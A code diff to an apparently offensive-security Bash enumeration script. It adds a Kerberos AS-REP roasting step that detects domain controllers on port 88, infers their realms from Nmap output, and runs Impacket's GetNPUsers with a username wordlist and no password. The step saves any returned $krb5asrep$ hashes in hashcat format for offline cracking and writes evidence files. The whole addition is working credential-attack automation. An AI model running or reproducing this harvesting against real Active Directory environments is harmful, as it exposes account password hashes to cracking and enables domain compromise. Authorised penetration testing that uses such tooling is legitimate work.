@@ -72,6 +72,98 @@ run_kerberos_nse_check() {
   rm -rf "$temp_root" "$realm_file"
 }
 
+# Run Impacket's offline-safe AS-REP request against verified Kerberos hosts.
+# A host is promoted to Findings Summary only when the command succeeds and
+# the saved output contains a syntactically valid hashcat $krb5asrep$ record.
+run_asrep_roasting_check() {
+  local open_targets realm_file temp_output hash_output evidence_file
+  local host realm host_slug asrep_cmd found=0
+
+  printf '%sChecking Kerberos AS-REP Roasting (88)%s\n' "$CLR_CYAN" "$CLR_RESET"
+  if ! has_open_port tcp 88; then
+    printf '%sNo Kerberos AS-REP Roasting (88) Found%s\n' "$CLR_YELLOW" "$CLR_RESET"
+    return 0
+  fi
+  if [[ ! -s "$KERBEROS_USER_WORDLIST" ]]; then
+    printf '%sKerberos AS-REP Roasting: Incomplete: username wordlist is unavailable. Details: %s%s\n' \
+      "$CLR_YELLOW" "$KERBEROS_USER_WORDLIST" "$CLR_RESET"
+    return 0
+  fi
+
+  open_targets="$(open_targets_file_for_ports tcp 88 asrep)"
+  realm_file="$(mktemp "${TMPDIR:-/tmp}/bident_asrep_realms.XXXXXX")"
+  kerberos_realm_rows \
+    | awk -F '\t' '
+        NR == FNR {allowed[$1]=1; next}
+        allowed[$1] {
+          key=$1 SUBSEP $2
+          if (!seen[key]++) {
+            if (!($1 in order)) order[++count_hosts]=$1
+            count_realms[$1]++
+            realm_for_host[$1]=$2
+          }
+        }
+        END {
+          for (i=1; i<=count_hosts; i++) {
+            host=order[i]
+            if (count_realms[host] == 1) print host "\t" realm_for_host[host]
+          }
+        }
+      ' \
+        <(awk '{print $1}' "$open_targets") - > "$realm_file"
+  if [[ ! -s "$realm_file" ]]; then
+    printf '%sKerberos AS-REP Roasting: Incomplete: no unambiguous trusted realm found in saved Nmap service/version results.%s\n' \
+      "$CLR_YELLOW" "$CLR_RESET"
+    rm -f "$realm_file"
+    return 0
+  fi
+
+  if asrep_cmd="$(resolve_command impacket-GetNPUsers 2>/dev/null)"; then
+    :
+  elif asrep_cmd="$(resolve_command GetNPUsers.py 2>/dev/null)"; then
+    :
+  else
+    asrep_cmd='impacket-GetNPUsers'
+  fi
+
+  while IFS=$'\t' read -r host realm; do
+    [[ -n "$host" && -n "$realm" ]] || continue
+    host_slug="$(printf '%s' "$host" | tr '.:' '__' | tr -c '[:alnum:]_-' '_')"
+    temp_output="$(mktemp "${TMPDIR:-/tmp}/bident_asrep_output.XXXXXX")"
+    hash_output="${TOOL_DIR}/hashes_asreproast_${host_slug}.txt"
+    evidence_file="${TOOL_DIR}/asrep_tcp_88_${host_slug}.txt"
+    rm -f "$hash_output" "$evidence_file"
+
+    if run_external_capture 'Kerberos AS-REP Roasting' "$temp_output" \
+      "$asrep_cmd" -dc-ip "$host" "${realm}/" \
+      -usersfile "$KERBEROS_USER_WORDLIST" -format hashcat \
+      -outputfile "$hash_output" -no-pass; then
+      if asrep_hash_lines "$hash_output" > "${temp_output}.hashes"; then
+        {
+          append_command_header "$evidence_file" "$asrep_cmd" -dc-ip "$host" "${realm}/" \
+            -usersfile "$KERBEROS_USER_WORDLIST" -format hashcat \
+            -outputfile "$hash_output" -no-pass
+          printf 'AS-REP target: %s:88\nDomain: %s\n\n' "$host" "$realm"
+          printf 'Command output:\n'
+          cat "$temp_output"
+          printf '\nSaved AS-REP hashes:\n'
+          cat "${temp_output}.hashes"
+        } >> "$evidence_file"
+        cp "${temp_output}.hashes" "$hash_output"
+        found=1
+      else
+        rm -f "$hash_output"
+      fi
+    fi
+    rm -f "$temp_output" "${temp_output}.hashes"
+  done < "$realm_file"
+
+  if [[ "$found" -gt 0 ]]; then
+    printf '%s[+] Kerberos AS-REP Roasting: Found and verified.%s\n' "$CLR_GREEN" "$CLR_RESET"
+  fi
+  rm -f "$realm_file"
+}
+
 main() {
   if [[ "${1:-}" == "-h" || "${1:-}" == "--help" ]]; then
     usage
@@ -471,6 +563,7 @@ main() {
     nmap -d -n -sV "-${TIMING}" --script-timeout "$SCRIPT_TIMEOUT" --min-rate "$NSE_MIN_RATE" --script 'ajp-* and not dos' -p 8009 -oN ${NSE_DIR}/s_ajp.txt -iL "$(open_targets_file_for_ports tcp 8009 ajp)" --open
   
   run_kerberos_nse_check
+  run_asrep_roasting_check
   
   run_if_open "POP3 NSE" tcp "110,995" \
     nmap -d -n -sV "-${TIMING}" --script-timeout "$SCRIPT_TIMEOUT" --min-rate "$NSE_MIN_RATE" --script 'pop3-capabilities or pop3-ntlm-info' -p 110,995 -oN ${NSE_DIR}/s_pop3.txt -iL "$(open_targets_file_for_ports tcp 110,995 pop3)" --open
